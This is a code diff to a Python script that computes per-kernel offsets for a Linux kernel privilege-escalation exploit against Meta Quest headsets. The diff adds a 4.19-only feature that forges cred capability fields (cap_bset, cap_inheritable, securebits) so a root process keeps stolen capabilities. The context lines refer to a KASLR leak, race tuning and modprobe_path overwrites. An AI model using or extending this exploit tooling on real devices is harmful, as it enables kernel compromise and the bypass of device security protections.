@@ -14,6 +14,8 @@ kallsyms to an ELF with vmlinux-to-elf, and derives every offset the exploit nee
   * exploit tuning constants (race pacing, pointer addends inside modprobe_path)
   * per-kernel KASLR leak register, sk_data_ready target, and feature flags
     (CFI, io_uring, AF_UNIX stream order-3 reclaim)
+  * the 4.19-only Q2/Quest Pro capability-bounding-set raise feature and its
+    cap_inheritable/cap_bset cred offsets
 
 Inspired by fuguquest's port.py.
 
@@ -464,15 +466,27 @@ def main():
                   file=sys.stderr)
 
         cred_alloc = (cred_size + 63) & ~63   # cred_jar uses SLAB_HWCACHE_ALIGN (64B line)
+        # Q2 and Quest Pro use the 4.19 kernel and need the Phase 3 cap_bset /
+        # cap_inheritable raise so a root exec keeps the forged capabilities.
+        # Keep this off for the 5.10 Quest 3/3S targets.
+        cap_bset_raise = bool(release and release.startswith("4.19"))
+        cred_cap_fields = {
+            "cap_permitted": hex(need(cred_fields, "cap_permitted", "cred")),
+            "cap_effective": hex(need(cred_fields, "cap_effective", "cred")),
+        }
+        if cap_bset_raise:
+            cred_cap_fields["securebits"] = hex(
+                need(cred_fields, "securebits", "cred"))
+            cred_cap_fields["cap_inheritable"] = hex(
+                need(cred_fields, "cap_inheritable", "cred"))
+            cred_cap_fields["cap_bset"] = hex(
+                need(cred_fields, "cap_bset", "cred"))
 
         offsets_structs = {
             "cred": {
                 "size": hex(cred_size),
                 "alloc_size": hex(cred_alloc),
-                "fields": {
-                    "cap_permitted": hex(need(cred_fields, "cap_permitted", "cred")),
-                    "cap_effective": hex(need(cred_fields, "cap_effective", "cred")),
-                },
+                "fields": cred_cap_fields,
             },
             "sock_common": {
                 "size": hex(sc_size),
@@ -599,6 +613,7 @@ def main():
                     "cfi": has_cfi,
                     "io_uring": has_io_uring,
                     "af_unix_stream": has_af_unix_stream,
+                    "cap_bset_raise": cap_bset_raise,
                 },
                 "symbols": {
                     "ctype": hex(sym_off["_ctype"]),
